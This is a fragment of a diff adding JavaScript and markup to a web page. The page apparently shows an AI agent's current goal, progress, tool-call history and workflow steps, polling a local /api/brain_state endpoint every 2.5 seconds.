+      }
+      function renderBrainState(d){
+        if(!d) return;
+        var gEl = document.getElementById("brainCurGoal");
+        if(gEl) gEl.innerText = (d.current_goal && String(d.current_goal).trim()) ? d.current_goal : "（空）大脑尚未记录目标";
+        var pEl = document.getElementById("brainCurProg");
+        if(pEl) pEl.innerText = (d.current_progress && String(d.current_progress).trim()) ? d.current_progress : "—";
+
+        var tEl = document.getElementById("brainToolHist");
+        if(tEl){
+          var tools = Array.isArray(d.tool_calls) ? d.tool_calls : [];
+          if(tools.length){
+            var lines = [];
+            for(var i=0;i<tools.length;i++){
+              var tc = tools[i];
+              lines.push("<span style='color:#00f0ff'>" + (tc.time_str || "") + " " + escHtml(tc.tool || "") + "</span> " + escHtml(tc.args || ""));
+            }
+            tEl.innerHTML = lines.join("<br>");
+          } else {
+            tEl.innerText = "暂无工具调用";
+          }
+        }
+
+        var wEl = document.getElementById("brainWorkflow");
+        var wCnt = document.getElementById("brainWfCnt");
+        var steps = Array.isArray(d.workflow_steps) ? d.workflow_steps : [];
+        if(wCnt) wCnt.innerText = steps.length + " 步";
+        if(wEl){
+          if(steps.length){
+            var sl = [];
+            for(var j=0;j<steps.length;j++){ sl.push((j+1) + ". " + escHtml(steps[j])); }
+            wEl.innerHTML = sl.join("<br>");
+          } else {
+            wEl.innerText = "无";
+          }
+        }
+      }
+      setInterval(function(){
+        fetch(API+"/api/brain_state").then(function(r){return r.json();}).then(renderBrainState).catch(function(){});
+      }, 2500);
+      fetch(API+"/api/brain_state").then(function(r){return r.json();}).then(renderBrainState).catch(function(){});
+
+    })();
+  </script>
+</body>
+</html>
+<style>@media (max-width: 768px) { body { zoom: 0.45; } }</style>
